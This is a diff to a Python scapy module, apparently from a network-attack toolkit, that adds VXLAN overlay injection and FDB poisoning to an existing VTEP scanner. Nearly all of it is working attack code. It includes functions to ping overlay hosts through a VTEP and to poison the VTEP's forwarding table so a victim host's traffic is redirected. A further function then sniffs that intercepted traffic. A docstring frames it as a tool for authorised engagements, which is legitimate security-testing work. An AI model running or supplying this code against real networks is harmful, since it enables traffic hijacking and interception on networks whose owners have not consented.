@@ -18,11 +18,12 @@ minimal and aimed at a single authorised target during an engagement.
 """
 
 from scapy.all import (
-    Ether, IP, UDP, ARP, VXLAN, RandShort, AsyncSniffer, sendp, conf,
+    Ether, IP, UDP, ARP, ICMP, Raw, VXLAN, RandShort, AsyncSniffer, sendp, conf,
 )
 
 import ipaddress
 import random
+import time as _time
 
 import sys
 sys.path.append("..")
@@ -218,3 +219,196 @@ def scan(target_ip, vnis, overlay_cidr, iface, ports=None, timeout=2.0,
                     h['port'] = port
                     results[vni].append(h)
     return results
+
+
+# ---------------------------------------------------------------------------
+# Phase 2 -- overlay injection & FDB poisoning
+#
+# Once scan() has confirmed a VTEP serves a VNI, the same flood-and-learn flaw
+# lets us act *on* the overlay, not just enumerate it. A VTEP decapsulates any
+# VXLAN frame we send for that VNI and bridges the inner Ethernet frame onto the
+# segment as if it had arrived from a legitimate peer. Two primitives follow:
+#
+#   * reach_overlay() -- encapsulate an arbitrary inner frame (we use an ICMP
+#     echo) toward an overlay host and capture the re-encapsulated reply. A
+#     returned echo-reply is proof of a live L3 foothold on the segment.
+#   * poison_fdb() -- repeatedly announce a chosen inner MAC so the victim VTEP
+#     learns {that MAC -> our underlay IP}. Overlay traffic for that MAC (a
+#     spoofed victim host, or ff:ff:.. to pull broadcast/unknown-unicast) then
+#     floods back to us, giving an interception foothold.
+#
+# This mirrors Tung Hoang's manual follow-through; routopsy's existing OSPF/BGP
+# engine is what you point at the overlay once reach_overlay() confirms access.
+# ---------------------------------------------------------------------------
+
+
+def encapsulate(target_ip, vni, inner_frame, port=VXLAN_DEFAULT_PORT):
+    """Wrap an arbitrary inner Ethernet frame in a VXLAN packet to ``target_ip``.
+
+    ``inner_frame`` must be a scapy frame starting with an Ether layer. Returns
+    the full IP/UDP/VXLAN/inner packet (no outer Ether -- send with sendp over a
+    L2 Ether() like the probes do, so the NIC fills the underlay header).
+    """
+    outer = IP(dst=target_ip) / UDP(sport=RandShort(), dport=port)
+    vxlan = VXLAN(vni=vni, flags=VXLAN_FLAG_VNI_VALID)
+    return outer / vxlan / inner_frame
+
+
+def resolve_overlay_mac(target_ip, vni, overlay_target_ip, overlay_src_ip, iface,
+                        port=VXLAN_DEFAULT_PORT, src_mac=None, timeout=2.0):
+    """ARP-resolve one overlay host through the VTEP. Returns its MAC or None.
+
+    Sends a single encapsulated ARP request and returns the hardware address of
+    whatever answers for ``overlay_target_ip`` on ``vni``.
+    """
+    if src_mac is None:
+        src_mac = random_unicast_mac()
+    bpf = 'udp and src host {} and (port {})'.format(target_ip, port)
+    sniffer = AsyncSniffer(iface=iface, filter=bpf, store=True)
+    sniffer.start()
+    probe = build_probe(target_ip, vni, overlay_target_ip, overlay_src_ip,
+                        port=port, src_mac=src_mac)
+    sendp(Ether() / probe, iface=iface, verbose=0)
+    _time.sleep(timeout)
+    captured = sniffer.stop() or []
+    for pkt in captured:
+        info = parse_reply(pkt, port=port)
+        if not info or info['vni'] != vni:
+            continue
+        if info['inner_src_ip'] == overlay_target_ip and info['inner_src_mac']:
+            return info['inner_src_mac']
+    return None
+
+
+def reach_overlay(target_ip, vni, overlay_target_ip, overlay_src_ip, iface,
+                  port=VXLAN_DEFAULT_PORT, src_mac=None, timeout=2.0,
+                  resolve=True):
+    """Prove an L3 foothold: ICMP-echo an overlay host through the VTEP.
+
+    ARP-resolves ``overlay_target_ip`` (unless ``resolve`` is False, in which
+    case the echo is sent to broadcast), encapsulates an ICMP echo request from
+    our spoofed overlay IP/MAC, and listens for the re-encapsulated echo reply.
+
+    Returns a dict ``{reached, target_mac, reply_src_ip, reply_src_mac, rtt_ms}``
+    where ``reached`` is True iff an echo reply came back to our overlay source.
+    """
+    if src_mac is None:
+        src_mac = random_unicast_mac()
+    result = {
+        'reached': False,
+        'target_mac': None,
+        'reply_src_ip': None,
+        'reply_src_mac': None,
+        'rtt_ms': None,
+    }
+
+    target_mac = BROADCAST_MAC
+    if resolve:
+        resolved = resolve_overlay_mac(target_ip, vni, overlay_target_ip,
+                                       overlay_src_ip, iface, port=port,
+                                       src_mac=src_mac, timeout=timeout)
+        if resolved:
+            target_mac = resolved
+            result['target_mac'] = resolved
+
+    icmp_id = random.randint(0, 0xFFFF)
+    icmp_seq = random.randint(0, 0xFFFF)
+    inner = (Ether(src=src_mac, dst=target_mac) /
+             IP(src=overlay_src_ip, dst=overlay_target_ip) /
+             ICMP(type=8, id=icmp_id, seq=icmp_seq) /
+             Raw(load=b'routopsy-vxlan'))
+    pkt = encapsulate(target_ip, vni, inner, port=port)
+
+    bpf = 'udp and src host {} and (port {})'.format(target_ip, port)
+    sniffer = AsyncSniffer(iface=iface, filter=bpf, store=True)
+    sniffer.start()
+    sent_at = _time.time()
+    sendp(Ether() / pkt, iface=iface, verbose=0)
+    _time.sleep(timeout)
+    captured = sniffer.stop() or []
+
+    for p in captured:
+        if not p.haslayer(VXLAN):
+            continue
+        vx = p[VXLAN]
+        if vx.vni != vni:
+            continue
+        payload = vx.payload
+        if not payload.haslayer(ICMP) or not payload.haslayer(IP):
+            continue
+        icmp = payload[ICMP]
+        ip = payload[IP]
+        # echo-reply (type 0) addressed back to our overlay source, matching id.
+        if icmp.type == 0 and icmp.id == icmp_id and ip.dst == overlay_src_ip:
+            result['reached'] = True
+            result['reply_src_ip'] = ip.src
+            result['reply_src_mac'] = payload[Ether].src if payload.haslayer(Ether) else None
+            # Use the capture timestamp (libpcap) for a real round-trip figure;
+            # wall-clock after the sniffer's sleep would just echo ``timeout``.
+            reply_at = float(getattr(p, 'time', 0)) or _time.time()
+            result['rtt_ms'] = round((reply_at - sent_at) * 1000, 2)
+            break
+    return result
+
+
+def poison_fdb(target_ip, vni, spoof_mac, overlay_src_ip, iface,
+               port=VXLAN_DEFAULT_PORT, count=5, interval=0.2,
+               overlay_target_ip=None):
+    """Teach the victim VTEP {``spoof_mac`` -> our underlay IP} via ARP floods.
+
+    Sends ``count`` VXLAN-encapsulated gratuitous-style ARP frames whose inner
+    source MAC is ``spoof_mac``. The VTEP learns the mapping in its FDB, so
+    overlay frames destined to ``spoof_mac`` are then tunnelled to us. Use a
+    victim host's MAC to hijack its unicast traffic, or ``ff:ff:ff:ff:ff:ff`` to
+    draw broadcast / unknown-unicast flooding.
+
+    ``overlay_target_ip`` is the ARP's target (defaults to the source IP, i.e. a
+    gratuitous ARP announcing ourselves). Returns the number of frames sent.
+    """
+    if overlay_target_ip is None:
+        overlay_target_ip = overlay_src_ip
+    inner = (Ether(src=spoof_mac, dst=BROADCAST_MAC) /
+             ARP(op=2, hwsrc=spoof_mac, psrc=overlay_src_ip,
+                 hwdst=BROADCAST_MAC, pdst=overlay_target_ip))
+    pkt = encapsulate(target_ip, vni, inner, port=port)
+    sent = 0
+    for _ in range(count):
+        sendp(Ether() / pkt, iface=iface, verbose=0)
+        sent += 1
+        if interval:
+            _time.sleep(interval)
+    return sent
+
+
+def sniff_overlay(target_ip, iface, port=VXLAN_DEFAULT_PORT, timeout=10.0,
+                  vni=None):
+    """Passively capture VXLAN frames from a VTEP and decode the inner traffic.
+
+    Useful after poison_fdb() to see the overlay BUM / unicast now flooding to
+    us. Returns a list of dicts describing each decapsulated inner frame.
+    """
+    bpf = 'udp and src host {} and (port {})'.format(target_ip, port)
+    sniffer = AsyncSniffer(iface=iface, filter=bpf, store=True)
+    sniffer.start()
+    _time.sleep(timeout)
+    captured = sniffer.stop() or []
+
+    seen = []
+    for p in captured:
+        if not p.haslayer(VXLAN):
+            continue
+        vx = p[VXLAN]
+        if vni is not None and vx.vni != vni:
+            continue
+        payload = vx.payload
+        rec = {
+            'vni': vx.vni,
+            'outer_src': p[IP].src if p.haslayer(IP) else None,
+            'eth_src': payload[Ether].src if payload.haslayer(Ether) else None,
+            'eth_dst': payload[Ether].dst if payload.haslayer(Ether) else None,
+            'inner_src_ip': payload[IP].src if payload.haslayer(IP) else None,
+            'inner_dst_ip': payload[IP].dst if payload.haslayer(IP) else None,
+            'summary': payload.summary() if hasattr(payload, 'summary') else None,
+        }
+        seen.append(rec)
+    return seen
